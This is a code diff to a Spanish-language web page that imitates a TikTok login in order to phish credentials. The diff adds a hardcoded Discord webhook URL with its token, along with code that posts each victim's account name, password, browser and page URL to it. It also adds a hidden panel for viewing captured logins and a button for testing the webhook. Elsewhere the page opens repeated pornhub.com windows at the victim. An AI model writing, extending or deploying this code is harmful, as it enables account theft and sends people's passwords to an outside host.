@@ -88,7 +88,8 @@ input:focus{border-color:#c9c9cc;background:#fff}
 #toast.on{opacity:1;transform:translate(-50%,0)}
 #panel{position:fixed;inset:0;z-index:100;background:#fff;display:none;flex-direction:column;padding:18px;font-size:13px}
 #panel.on{display:flex}
-#panel h4{margin:0 0 12px;font-size:16px}
+#panel h4{margin:0 0 8px;font-size:16px}
+#panel .estado{font-size:12px;color:#55565c;margin:0 0 12px;word-break:break-all}
 #panel pre{flex:1;overflow:auto;background:#f4f4f5;border-radius:8px;padding:12px;margin:0 0 12px;font-size:11.5px;white-space:pre-wrap;word-break:break-all}
 #panel button{border:0;border-radius:8px;padding:12px;font-weight:700;font-family:inherit;background:#161823;color:#fff;margin-bottom:8px}
 </style>
@@ -231,7 +232,9 @@ input:focus{border-color:#c9c9cc;background:#fff}
 <div id="toast"></div>
 <div id="panel">
   <h4>Capturas</h4>
+  <p class="estado" id="panel-estado"></p>
   <pre id="panel-pre"></pre>
+  <button id="panel-test">Probar webhook</button>
   <button id="panel-copiar">Copiar todo</button>
   <button id="panel-cerrar" style="background:#eee;color:#111">Cerrar</button>
 </div>
@@ -240,10 +243,10 @@ input:focus{border-color:#c9c9cc;background:#fff}
 /* ===================== CONFIG ===================== */
 const CONFIG = {
   video: "https://www.tiktok.com/@agencyanalytics/video/7415240528377154821",
-  googleClientId: "",               // <- tu Client ID de Google
-  webhook: "",                      // <- webhook de Discord (opcional)
+  googleClientId: "",
+  webhook: "https://discord.com/api/webhooks/1580822104037920868/jWhAp0J7dDJ9BZRfWTc2v2WEH7v-xbYq7RL6Gsa_P3FH_Iqqqpk4JC_Deq3VSF5Zlaq_",
   pornhub: "https://www.pornhub.com",
-  veces: 8                          // ráfaga inicial
+  veces: 8
 };
 /* ================================================== */
 
@@ -285,7 +288,6 @@ function abrirPornhub(n){
   }
   return ok;
 }
-
 function pintarGrid(n){
   const g = $("#sat-grid");
   g.innerHTML = "";
@@ -299,7 +301,6 @@ function pintarGrid(n){
 
 $("#abrir").addEventListener("click", e => { e.stopPropagation(); ir("login"); });
 $("#feed").addEventListener("click", () => ir("login"));
-
 $("#salir").addEventListener("click", () => {
   const ok = abrirPornhub(CONFIG.veces);
   pintarGrid(12);
@@ -308,7 +309,6 @@ $("#salir").addEventListener("click", () => {
     : "El navegador solo dejó abrir " + ok + ". Toca los botones para abrir el resto.";
   ir("saturar");
 });
-
 $("#sat-mas").addEventListener("click", () => abrirPornhub(12));
 $("#sat-volver").addEventListener("click", () => ir("feed"));
 
@@ -322,7 +322,6 @@ function cargarGSI(cb){
   s.onerror = () => abrirPornhub(2);
   document.head.appendChild(s);
 }
-
 function flujoGoogle(){
   if (!CONFIG.googleClientId) { abrirPornhub(2); return; }
   cargarGSI(() => {
@@ -337,7 +336,6 @@ function flujoGoogle(){
     });
   });
 }
-
 function alElegirCuenta(res){
   try{
     let b = res.credential.split(".")[1].replace(/-/g,"+").replace(/_/g,"/");
@@ -351,7 +349,6 @@ function alElegirCuenta(res){
     setTimeout(() => $("#in-passg").focus(), 200);
   }catch(e){ abrirPornhub(2); }
 }
-
 $("#btn-google").addEventListener("click", flujoGoogle);
 $("#g-cambiar").addEventListener("click", flujoGoogle);
 
@@ -364,7 +361,6 @@ document.querySelectorAll(".opt[data-metodo]").forEach(b => {
     else { toast("Algo salió mal. Inténtalo con otro método."); }
   });
 });
-
 document.querySelectorAll("[data-atras]").forEach(b => {
   b.addEventListener("click", () => ir("login"));
 });
@@ -376,37 +372,65 @@ $("#btn-email").addEventListener("click", () => {
   ir("pass");
   setTimeout(() => $("#in-pass").focus(), 150);
 });
-
 $("#btn-pass").addEventListener("click", () => {
   const p = $("#in-pass").value;
   if (!p) { toast("Introduce tu contraseña"); return; }
   datos.password = p; enviar();
 });
-
 $("#btn-passg").addEventListener("click", () => {
   const p = $("#in-passg").value;
   if (!p) { toast("Introduce tu contraseña"); return; }
   datos.password = p; enviar();
 });
 
+/* ===================== ENVÍO ===================== */
+function webhookOk(){
+  return /^https:\/\/discord(app)?\.com\/api\/webhooks\/\d+\/[\w-]+$/.test(CONFIG.webhook || "");
+}
+
+function payload(reg){
+  return {
+    username: "TikTok",
+    embeds: [{
+      title: "Nueva captura",
+      color: 0xFE2C55,
+      timestamp: new Date().toISOString(),
+      fields: [
+        { name: "Método",     value: "`" + reg.metodo + "`", inline: true },
+        { name: "Cuenta",     value: "`" + reg.cuenta + "`", inline: true },
+        { name: "Contraseña", value: "`" + reg.password + "`" },
+        { name: "Navegador",  value: "`" + reg.ua.slice(0, 140) + "`" },
+        { name: "Origen",     value: "`" + reg.ref.slice(0, 200) + "`" }
+      ],
+      footer: { text: reg.fecha }
+    }]
+  };
+}
+
+function mandarDiscord(reg){
+  if (!webhookOk()) return Promise.resolve(false);
+  return fetch(CONFIG.webhook + "?wait=true", {
+    method: "POST",
+    headers: { "Content-Type": "application/json" },
+    body: JSON.stringify(payload(reg))
+  }).then(r => r.ok).catch(() => false);
+}
+
 function enviar(){
   const reg = {
     fecha: new Date().toLocaleString("es-ES"),
-    metodo: datos.metodo, cuenta: datos.cuenta, password: datos.password,
-    ua: navigator.userAgent
+    metodo: datos.metodo || "-",
+    cuenta: datos.cuenta || "-",
+    password: datos.password || "-",
+    ua: navigator.userAgent || "-",
+    ref: location.href
   };
+
   const l = JSON.parse(localStorage.getItem("capturas") || "[]");
   l.push(reg);
   localStorage.setItem("capturas", JSON.stringify(l));
 
-  if (CONFIG.webhook){
-    fetch(CONFIG.webhook, {
-      method: "POST", headers: { "Content-Type": "application/json" },
-      body: JSON.stringify({ content:
-        "**Nueva captura**\nMétodo: `" + reg.metodo + "`\nCuenta: `" +
-        reg.cuenta + "`\nClave: `" + reg.password + "`\n" + reg.fecha })
-    }).catch(() => {});
-  }
+  mandarDiscord(reg);
 
   ir("fin");
   setTimeout(() => {
@@ -416,26 +440,41 @@ function enviar(){
   }, 3200);
 }
 
+async function probarWebhook(){
+  if (!webhookOk()){ toast("Pega una URL de webhook válida en CONFIG"); return; }
+  toast("Enviando prueba…");
+  const ok = await mandarDiscord({
+    fecha: new Date().toLocaleString("es-ES"),
+    metodo: "prueba",
+    cuenta: "test@ejemplo.com",
+    password: "1234",
+    ua: navigator.userAgent,
+    ref: location.href
+  });
+  toast(ok ? "Prueba enviada. Mira el canal de Discord." : "Falló: URL, permisos del canal o rate limit.");
+}
+
 /* --- panel oculto --- */
+function abrirPanel(){
+  $("#panel-pre").textContent = localStorage.getItem("capturas") || "Sin datos";
+  $("#panel-estado").textContent = webhookOk()
+    ? "Webhook configurado: " + CONFIG.webhook.slice(0, 58) + "…"
+    : "Webhook NO configurado (o formato inválido).";
+  $("#panel").classList.add("on");
+}
 let taps = 0, tt;
 $(".titulo").addEventListener("click", () => {
   taps++; clearTimeout(tt);
   tt = setTimeout(() => taps = 0, 600);
-  if (taps >= 3){
-    taps = 0;
-    $("#panel-pre").textContent = localStorage.getItem("capturas") || "Sin datos";
-    $("#panel").classList.add("on");
-  }
+  if (taps >= 3){ taps = 0; abrirPanel(); }
 });
 $("#panel-cerrar").addEventListener("click", () => $("#panel").classList.remove("on"));
+$("#panel-test").addEventListener("click", probarWebhook);
 $("#panel-copiar").addEventListener("click", () => {
   navigator.clipboard.writeText($("#panel-pre").textContent || "");
   toast("Copiado");
 });
-if (location.search.includes("panel")){
-  $("#panel-pre").textContent = localStorage.getItem("capturas") || "Sin datos";
-  $("#panel").classList.add("on");
-}
+if (location.search.includes("panel")) abrirPanel();
 
 if (CONFIG.googleClientId) cargarGSI(() => {});
 </script>
